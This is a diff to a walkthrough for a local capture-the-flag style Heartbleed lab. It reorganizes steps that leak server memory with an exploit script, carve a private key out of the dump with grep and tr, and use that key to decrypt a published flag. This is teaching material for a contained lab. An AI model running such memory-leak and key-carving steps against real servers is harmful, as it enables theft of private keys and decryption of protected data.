@@ -28,21 +28,19 @@ newlines — so in memory the PEM's **newlines show up as `~` and its spaces as
 Convert `~`→newline and `_`→space to rebuild a real key file.
 
 ## Steps
+> Assumes the lab is already up. If not, see [docs/how-to-run.md](../../docs/how-to-run.md).
 ```bash
-# 1. lab up
-docker compose up --build
-
-# 2. download the published ciphertext (encrypted to the server's public key)
+# 1. download the published ciphertext (encrypted to the server's public key)
 curl -s http://localhost:8090/flag2.enc -o flag2.enc
 
-# 3. leak raw memory, then carve the key and undo the ~/_ encoding
+# 2. leak raw memory, then carve the key and undo the ~/_ encoding
 docker compose run --rm -T attacker python3 heartbleedExploit.py vulnerable --raw > leak.bin
 strings leak.bin \
   | grep -oE '[-]{5}BEGIN_PRIVATE_KEY[-]{5}~[A-Za-z0-9+/=~]+~[-]{5}END_PRIVATE_KEY[-]{5}' \
   | head -1 | tr '~_' '\n ' > key.pem
 openssl pkey -in key.pem -noout -check   # "Key is valid" means you carved it right
 
-# 4. decrypt the flag with the stolen key
+# 3. decrypt the flag with the stolen key
 openssl pkeyutl -decrypt -inkey key.pem -in flag2.enc
 ```
 
